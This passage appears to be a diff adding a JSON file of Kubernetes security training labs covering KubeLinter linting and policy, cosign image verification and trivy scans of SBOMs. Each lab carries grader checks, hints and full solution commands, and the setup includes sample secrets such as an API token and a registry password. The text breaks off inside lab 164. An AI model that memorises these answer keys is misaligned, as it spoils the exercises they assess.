@@ -1,0 +1,2667 @@
+[
+  {
+    "id": "lab-161",
+    "number": 161,
+    "title": "Lint Manifests with KubeLinter",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "supply-chain",
+      "kube-linter",
+      "static-analysis",
+      "securitycontext"
+    ],
+    "summary": "Fix every default KubeLinter finding in a Deployment manifest before it is applied.",
+    "scenario": "The CI pipeline runs `kube-linter lint` with its default checks on every manifest. `/root/manifests/orders-api.yaml` fails it.\n\n1. Fix the manifest until `kube-linter lint /root/manifests/orders-api.yaml` reports no errors. Do not use ignore annotations or a config file.\n2. Keep the application working: image `nginxinc/nginx-unprivileged:1.27-alpine` (it listens on 8080 and needs a writable `/tmp`), and `API_TOKEN` must come from the existing Secret `api-token` (key `token`).\n3. Apply it. Deployment `orders-api` in namespace `orders` must be ready.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: orders\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: api-token\n  namespace: orders\ntype: Opaque\nstringData:\n  token: 9f2c1e7a4b8d6f3a\n"
+      ],
+      "files": [
+        {
+          "path": "/root/manifests/orders-api.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: orders-api\n  namespace: orders\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: orders-api\n  template:\n    metadata:\n      labels:\n        app: orders-api\n    spec:\n      hostNetwork: true\n      containers:\n      - name: api\n        image: nginxinc/nginx-unprivileged\n        ports:\n        - containerPort: 8080\n        env:\n        - name: API_TOKEN\n          value: 9f2c1e7a4b8d6f3a\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The manifest passes KubeLinter's default checks",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kube-linter lint /root/manifests/orders-api.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/manifests/orders-api.yaml",
+            "pattern": "ignore-check.kube-linter.io",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The token comes from the Secret",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "orders-api",
+            "query": "spec.template.spec.containers[0].env[0].valueFrom.secretKeyRef.name",
+            "namespace": "orders",
+            "equals": "api-token"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n orders deploy/orders-api -- printenv API_TOKEN",
+            "matches": "^9f2c1e7a4b8d6f3a\\n?$"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "orders-api runs hardened",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "orders-api",
+            "query": "spec.template.spec.containers[0].image",
+            "namespace": "orders",
+            "equals": "nginxinc/nginx-unprivileged:1.27-alpine"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "orders-api",
+            "query": "spec.template.spec.hostNetwork",
+            "namespace": "orders",
+            "absent": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "orders-api",
+            "query": "status.readyReplicas",
+            "namespace": "orders",
+            "equals": 1
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Run `kube-linter lint <file>` and fix one check at a time; each message names its check and remediation.",
+        "cost": 5
+      },
+      {
+        "text": "`run-as-non-root`, `no-read-only-root-fs`, `drop-net-raw-capability`, `unset-cpu-requirements` and `unset-memory-requirements` are all fixed in the container spec. `host-network` is a pod-level field.",
+        "cost": 10
+      },
+      {
+        "text": "With a read-only root filesystem, mount an `emptyDir` at `/tmp` for nginx's temporary files.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kube-linter lint /root/manifests/orders-api.yaml",
+      "cat <<'EOF' > /root/manifests/orders-api.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: orders-api\n  namespace: orders\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: orders-api\n  template:\n    metadata:\n      labels:\n        app: orders-api\n    spec:\n      containers:\n      - name: api\n        image: nginxinc/nginx-unprivileged:1.27-alpine\n        ports:\n        - containerPort: 8080\n        env:\n        - name: API_TOKEN\n          valueFrom:\n            secretKeyRef:\n              name: api-token\n              key: token\n        resources:\n          requests:\n            cpu: 100m\n            memory: 64Mi\n          limits:\n            memory: 128Mi\n        securityContext:\n          runAsNonRoot: true\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n        volumeMounts:\n        - name: tmp\n          mountPath: /tmp\n      volumes:\n      - name: tmp\n        emptyDir: {}\nEOF",
+      "kube-linter lint /root/manifests/orders-api.yaml",
+      "kubectl apply -f /root/manifests/orders-api.yaml",
+      "kubectl get deploy orders-api -n orders"
+    ],
+    "explanation": "KubeLinter (from StackRox/Red Hat) checks manifests and Helm charts against a set of security and reliability rules. Its defaults cover the CKS essentials: privileged or root containers, host namespaces, writable root filesystems, sensitive host mounts, the Docker socket, missing resource requirements and secrets in plain environment variables.\n\nLinting in CI catches these before the API server sees them, which is cheaper than an admission rejection and far cheaper than a runtime incident. Treat its findings as defaults to fix rather than to suppress; when an exception is justified, record it next to the object with an annotation and a reason.",
+    "references": [
+      "https://docs.kubelinter.io/",
+      "https://github.com/stackrox/kube-linter"
+    ]
+  },
+  {
+    "id": "lab-162",
+    "number": 162,
+    "title": "Write a Team KubeLinter Policy",
+    "domain": 5,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "supply-chain",
+      "kube-linter",
+      "static-analysis",
+      "policy"
+    ],
+    "summary": "Configure which KubeLinter checks a team enforces and record a justified exception on the object that needs it.",
+    "scenario": "The platform team wants one KubeLinter policy for all monitoring manifests in `/root/monitoring/`.\n\n1. Create `/root/policy/.kube-linter.yaml` that keeps the default checks, **adds** `no-liveness-probe`, `no-readiness-probe` and `default-service-account`, and **excludes** `no-anti-affinity` (the lab cluster has one worker).\n2. `metrics-agent` must read the host's `/proc` (read-only). Do not exclude `sensitive-host-mounts` globally: add an ignore annotation for that one check to the DaemonSet object itself, with a short reason as its value.\n3. Lint the directory with your policy and save the output to `/root/policy/report.txt`. Only the `web` Deployment's missing probes and default ServiceAccount should remain.",
+    "setup": {
+      "files": [
+        {
+          "path": "/root/monitoring/metrics-agent.yaml",
+          "content": "apiVersion: apps/v1\nkind: DaemonSet\nmetadata:\n  name: metrics-agent\n  namespace: monitoring\nspec:\n  selector:\n    matchLabels:\n      app: metrics-agent\n  template:\n    metadata:\n      labels:\n        app: metrics-agent\n    spec:\n      serviceAccountName: metrics-agent\n      containers:\n      - name: agent\n        image: registry.corp.example.com/tools/report:1.0.0\n        resources:\n          requests:\n            cpu: 50m\n          limits:\n            memory: 64Mi\n        securityContext:\n          runAsNonRoot: true\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n        livenessProbe:\n          httpGet:\n            path: /healthz\n            port: 9100\n        readinessProbe:\n          httpGet:\n            path: /ready\n            port: 9100\n        volumeMounts:\n        - name: proc\n          mountPath: /host/proc\n          readOnly: true\n      volumes:\n      - name: proc\n        hostPath:\n          path: /proc\n"
+        },
+        {
+          "path": "/root/monitoring/web.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: monitoring\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginxinc/nginx-unprivileged:1.27-alpine\n        resources:\n          requests:\n            cpu: 50m\n          limits:\n            memory: 64Mi\n        securityContext:\n          runAsNonRoot: true\n          readOnlyRootFilesystem: true\n          allowPrivilegeEscalation: false\n          capabilities:\n            drop: [\"ALL\"]\n"
+        },
+        {
+          "path": "/root/policy/.keep",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The policy adds and excludes the right checks",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/root/policy/.kube-linter.yaml",
+            "query": "checks.include",
+            "includes": "no-liveness-probe"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/policy/.kube-linter.yaml",
+            "query": "checks.include",
+            "includes": "no-readiness-probe"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/policy/.kube-linter.yaml",
+            "query": "checks.include",
+            "includes": "default-service-account"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/policy/.kube-linter.yaml",
+            "query": "checks.exclude",
+            "equals": [
+              "no-anti-affinity"
+            ]
+          },
+          {
+            "type": "yamlPath",
+            "path": "/root/policy/.kube-linter.yaml",
+            "query": "checks.doNotAutoAddDefaults",
+            "absent": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The exception is scoped to metrics-agent",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/root/monitoring/metrics-agent.yaml",
+            "query": "metadata.annotations['ignore-check.kube-linter.io/sensitive-host-mounts']",
+            "matches": "\\S"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kube-linter lint --config /root/policy/.kube-linter.yaml /root/monitoring",
+            "notContains": "check: sensitive-host-mounts"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kube-linter lint --config /root/policy/.kube-linter.yaml /root/monitoring",
+            "notContains": "no-anti-affinity"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The report shows the remaining findings",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/policy/report.txt",
+            "pattern": "object: monitoring/web .*check: no-liveness-probe"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/policy/report.txt",
+            "pattern": "object: monitoring/web .*check: default-service-account"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/policy/report.txt",
+            "pattern": "metrics-agent",
+            "negate": true
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Config keys: `checks.include` and `checks.exclude` (lists of check names). Defaults stay on unless `doNotAutoAddDefaults: true`.",
+        "cost": 10
+      },
+      {
+        "text": "Annotation format: `ignore-check.kube-linter.io/<check-name>: \"<reason>\"` under `metadata.annotations` of the DaemonSet.",
+        "cost": 10
+      },
+      {
+        "text": "`kube-linter lint --config /root/policy/.kube-linter.yaml /root/monitoring > /root/policy/report.txt`. It exits 1 while findings remain.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /root/policy/.kube-linter.yaml\nchecks:\n  include:\n    - no-liveness-probe\n    - no-readiness-probe\n    - default-service-account\n  exclude:\n    - no-anti-affinity\nEOF",
+      "sed -i 's/^  namespace: monitoring$/  namespace: monitoring\\n  annotations:\\n    ignore-check.kube-linter.io\\/sensitive-host-mounts: \"reads host \\/proc read-only for node metrics\"/' /root/monitoring/metrics-agent.yaml",
+      "head -8 /root/monitoring/metrics-agent.yaml",
+      "kube-linter lint --config /root/policy/.kube-linter.yaml /root/monitoring > /root/policy/report.txt",
+      "cat /root/policy/report.txt"
+    ],
+    "explanation": "Scanners are only adopted when their signal is trustworthy. A shared config lets a team tighten the defaults (probes, dedicated ServiceAccounts) and drop checks that do not apply, so every finding is worth acting on.\n\nExceptions should be as narrow as possible: one check, on one object, with the reason stored next to the object where reviewers see it. Excluding `sensitive-host-mounts` globally would silently allow the next manifest to mount `/etc` or `/var/run/containerd/containerd.sock`.",
+    "references": [
+      "https://docs.kubelinter.io/#/configuring-kubelinter",
+      "https://docs.kubelinter.io/#/generated/checks"
+    ]
+  },
+  {
+    "id": "lab-163",
+    "number": 163,
+    "title": "Verify Images with a Key Stored in the Cluster",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "supply-chain",
+      "cosign",
+      "image-signing",
+      "secrets"
+    ],
+    "summary": "Use cosign's k8s:// key reference to verify running images against the release key kept in a Secret.",
+    "scenario": "The release public key is no longer distributed as a file: it lives in Secret `release-signing` in namespace `sigstore` (key `cosign.pub`).\n\n1. Without copying the key to disk, verify the image of every Deployment in namespace `shop` against it.\n2. Write the names of the Deployments whose image does **not** verify to `/root/unverified.txt`, one per line, sorted.\n3. Scale those Deployments to `0`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: sigstore\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: release-signing\n  namespace: sigstore\ntype: Opaque\ndata:\n  cosign.pub: LS0tLS1CRUdJTiBQVUJMSUMgS0VZLS0tLS0KZXlKcmFXNWtJam9pWTI5emFXZHVMWEIxWWlJc0ltdGxlVWxrSWpvaVkyOXljQzF5Wld4bFlYTmxMVEl3TWpZaQpmUT09Ci0tLS0tRU5EIFBVQkxJQyBLRVktLS0tLQo=\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: corp-pull\n  namespace: shop\ntype: kubernetes.io/dockerconfigjson\nstringData:\n  .dockerconfigjson: \"{\\\"auths\\\": {\\\"registry.corp.example.com\\\": {\\\"username\\\": \\\"robot-k8s-pull\\\", \\\"password\\\": \\\"Zq8u4Kp2vW7tR1xe\\\", \\\"auth\\\": \\\"cm9ib3QtazhzLXB1bGw6WnE4dTRLcDJ2Vzd0UjF4ZQ==\\\"}}}\"\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: default\n  namespace: shop\nimagePullSecrets:\n- name: corp-pull\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: frontend\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: frontend\n  template:\n    metadata:\n      labels:\n        app: frontend\n    spec:\n      containers:\n      - name: frontend\n        image: registry.corp.example.com/shop/frontend:1.4.0\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: registry.corp.example.com/shop/api:3.2.1\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      containers:\n      - name: worker\n        image: registry.corp.example.com/shop/worker:2.0.0\n        command: [\"/usr/local/bin/worker\"]\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: ledger\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: ledger\n  template:\n    metadata:\n      labels:\n        app: ledger\n    spec:\n      containers:\n      - name: ledger\n        image: registry.corp.example.com/payments/ledger:2.4.1\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The unverified Deployments are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/unverified.txt",
+            "matches": "^api\\nworker\\n?$"
+          },
+          {
+            "type": "historyMatches",
+            "pattern": "cosign verify .*k8s://sigstore/release-signing"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "They are stopped, the others keep running",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.replicas",
+            "namespace": "shop",
+            "equals": 0
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "worker",
+            "query": "spec.replicas",
+            "namespace": "shop",
+            "equals": 0
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "frontend",
+            "query": "status.readyReplicas",
+            "namespace": "shop",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "ledger",
+            "query": "status.readyReplicas",
+            "namespace": "shop",
+            "equals": 1
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "No key file was written",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "find /root -name '*.pub' | wc -l",
+            "matches": "^\\s*0$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`cosign verify --key k8s://<namespace>/<secret> <image>` reads `cosign.pub` from the Secret through your kubeconfig.",
+        "cost": 10
+      },
+      {
+        "text": "Loop over `kubectl get deploy -n shop -o jsonpath='{range .items[*]}{.metadata.name}{\" \"}{.spec.template.spec.containers[0].image}{\"\\n\"}{end}'`.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl scale deploy/<name> -n shop --replicas=0`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "for d in api frontend ledger worker; do i=$(kubectl get deploy $d -n shop -o jsonpath='{.spec.template.spec.containers[0].image}'); cosign verify --key k8s://sigstore/release-signing $i >/dev/null 2>&1 || echo $d; done > /root/unverified.txt",
+      "cat /root/unverified.txt",
+      "kubectl scale deploy/api deploy/worker -n shop --replicas=0",
+      "kubectl get deploy -n shop"
+    ],
+    "explanation": "cosign can read keys directly from Kubernetes Secrets (`k8s://namespace/name`) and from cloud KMS services. Keeping the public key in the cluster gives admission controllers and operators one authoritative copy, rotated in one place, and `cosign generate-key-pair k8s://ns/name` can create the whole key pair there without the private key touching a laptop.\n\nProtect that Secret like any other trust anchor: whoever can replace the public key can make their own signatures verify. Restrict `update` and `patch` on it to the release team and audit changes.",
+    "references": [
+      "https://docs.sigstore.dev/cosign/key_management/overview/#kubernetes-secret",
+      "https://docs.sigstore.dev/cosign/verifying/verify/"
+    ]
+  },
+  {
+    "id": "lab-164",
+    "number": 164,
+    "title": "Triage Vulnerabilities from SBOMs",
+    "domain": 5,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "supply-chain",
+      "sbom",
+      "trivy",
+      "vulnerability-management"
+    ],
+    "summary": "Scan stored SBOMs instead of images to find which releases are affected by critical vulnerabilities.",
+    "scenario": "Release SBOMs (CycloneDX) for the platform's vendored images are archived in `/root/sboms/`. The images themselves are not available on this machine.\n\n1. Scan each SBOM with trivy. Write the file names (for example `cache.cdx.json`) of the SBOMs that contain at least one **CRITICAL** vulnerability to `/root/critical-sboms.txt`, one per line, sorted.\n2. Save the full JSON scan result of `build-agent.cdx.json` to `/root/build-agent-scan.json`.",
+    "setup": {
+      "files": [
+        {
+          "path": "/root/sboms/ingress.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:43921d74-8ed3-4b2b-a8cb-49bddafea702\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/nginx:1.27\",\n      \"type\": \"container\",\n      \"name\": \"nginx:1.27\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"docker.io/library/nginx@sha256:04ba374043ccd2fc5c593885c0eacddebabd5ca375f9323666f28dfd5a9710e3\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"c1577801-c7ef-400a-a132-3c70aadd2765\",\n      \"type\": \"operating-system\",\n      \"name\": \"debian\",\n      \"version\": \"12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/apt@2.6.1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"apt\",\n      \"version\": \"2.6.1\",\n      \"purl\": \"pkg:deb/debian/apt@2.6.1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/base-files@12.4%2Bdeb12u8?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"base-files\",\n      \"version\": \"12.4+deb12u8\",\n      \"purl\": \"pkg:deb/debian/base-files@12.4%2Bdeb12u8?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/bash@5.2.15-2%2Bb7?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"bash\",\n      \"version\": \"5.2.15-2+b7\",\n      \"purl\": \"pkg:deb/debian/bash@5.2.15-2%2Bb7?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/ca-certificates@20230311?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates\",\n      \"version\": \"20230311\",\n      \"purl\": \"pkg:deb/debian/ca-certificates@20230311?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/coreutils@9.1-1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"coreutils\",\n      \"version\": \"9.1-1\",\n      \"purl\": \"pkg:deb/debian/coreutils@9.1-1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libc6@2.36-9%2Bdeb12u7?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"libc6\",\n      \"version\": \"2.36-9+deb12u7\",\n      \"purl\": \"pkg:deb/debian/libc6@2.36-9%2Bdeb12u7?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libexpat1@2.5.0-1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"libexpat1\",\n      \"version\": \"2.5.0-1\",\n      \"purl\": \"pkg:deb/debian/libexpat1@2.5.0-1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/libssl3@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.0.15-1~deb12u1\",\n      \"purl\": \"pkg:deb/debian/libssl3@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/nginx@1.27\",\n      \"type\": \"library\",\n      \"name\": \"nginx\",\n      \"version\": \"1.27\",\n      \"purl\": \"pkg:generic/nginx@1.27\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/openssl@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"openssl\",\n      \"version\": \"3.0.15-1~deb12u1\",\n      \"purl\": \"pkg:deb/debian/openssl@3.0.15-1~deb12u1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/tzdata@2024b-0%2Bdeb12u1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"tzdata\",\n      \"version\": \"2024b-0+deb12u1\",\n      \"purl\": \"pkg:deb/debian/tzdata@2024b-0%2Bdeb12u1?arch=amd64&distro=debian-12.7\"\n    },\n    {\n      \"bom-ref\": \"pkg:deb/debian/zlib1g@1%3A1.2.13.dfsg-1?arch=amd64&distro=debian-12.7\",\n      \"type\": \"library\",\n      \"name\": \"zlib1g\",\n      \"version\": \"1:1.2.13.dfsg-1\",\n      \"purl\": \"pkg:deb/debian/zlib1g@1%3A1.2.13.dfsg-1?arch=amd64&distro=debian-12.7\"\n    }\n  ]\n}\n"
+        },
+        {
+          "path": "/root/sboms/static-site.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:b8bfb462-be0c-4091-a9c2-8433b55a10a2\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/nginx:1.27-alpine\",\n      \"type\": \"container\",\n      \"name\": \"nginx:1.27-alpine\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"docker.io/library/nginx@sha256:2140dad235c130ac861018a4e13a6bc8aea3a35f3a40e20c1b060d51a7efd250\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"b0fc537d-1b52-4e93-a21c-9e2504a5797f\",\n      \"type\": \"operating-system\",\n      \"name\": \"alpine\",\n      \"version\": \"3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"alpine-baselayout\",\n      \"version\": \"3.6.5-r0\",\n      \"purl\": \"pkg:apk/alpine/alpine-baselayout@3.6.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"apk-tools\",\n      \"version\": \"2.14.4-r0\",\n      \"purl\": \"pkg:apk/alpine/apk-tools@2.14.4-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"busybox\",\n      \"version\": \"1.36.1-r29\",\n      \"purl\": \"pkg:apk/alpine/busybox@1.36.1-r29?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"ca-certificates-bundle\",\n      \"version\": \"20240705-r0\",\n      \"purl\": \"pkg:apk/alpine/ca-certificates-bundle@20240705-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libcrypto3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libcrypto3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libexpat@2.6.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libexpat\",\n      \"version\": \"2.6.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libexpat@2.6.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"libssl3\",\n      \"version\": \"3.3.2-r0\",\n      \"purl\": \"pkg:apk/alpine/libssl3@3.3.2-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"musl\",\n      \"version\": \"1.2.5-r0\",\n      \"purl\": \"pkg:apk/alpine/musl@1.2.5-r0?arch=amd64&distro=alpine-3.20.3\"\n    },\n    {\n      \"bom-ref\": \"pkg:generic/nginx@1.27\",\n      \"type\": \"library\",\n      \"name\": \"nginx\",\n      \"version\": \"1.27\",\n      \"purl\": \"pkg:generic/nginx@1.27\"\n    },\n    {\n      \"bom-ref\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\",\n      \"type\": \"library\",\n      \"name\": \"zlib\",\n      \"version\": \"1.3.1-r1\",\n      \"purl\": \"pkg:apk/alpine/zlib@1.3.1-r1?arch=amd64&distro=alpine-3.20.3\"\n    }\n  ]\n}\n"
+        },
+        {
+          "path": "/root/sboms/reports.cdx.json",
+          "content": "{\n  \"$schema\": \"http://cyclonedx.org/schema/bom-1.6.schema.json\",\n  \"bomFormat\": \"CycloneDX\",\n  \"specVersion\": \"1.6\",\n  \"serialNumber\": \"urn:uuid:badf65ad-0338-4441-a2a5-aa59c6caad2b\",\n  \"version\": 1,\n  \"metadata\": {\n    \"timestamp\": \"2026-01-15T09:00:00+00:00\",\n    \"tools\": {\n      \"components\": [\n        {\n          \"type\": \"application\",\n          \"group\": \"aquasecurity\",\n          \"name\": \"trivy\",\n          \"version\": \"0.56.2\"\n        }\n      ]\n    },\n    \"component\": {\n      \"bom-ref\": \"pkg:oci/python:3.12-slim\",\n      \"type\": \"container\",\n      \"name\": \"python:3.12-slim\",\n      \"properties\": [\n        {\n          \"name\": \"aquasecurity:trivy:RepoDigest\",\n          \"value\": \"docker.io/library/python@sha256:2b0079146a74e23bf4ae8f6a28e1b484c6292f6fb904cbb51825b4a19812fcd8\"\n        },\n        {\n          \"name\": \"aquasecurity:trivy:SchemaVersion\",\n          \"value\": \"2\"\n        }\n      ]\n    }\n  },\n  \"components\": [\n    {\n      \"bom-ref\": \"c5caf6cf-614a-41b7-ac32-0e835233d17e\",\n    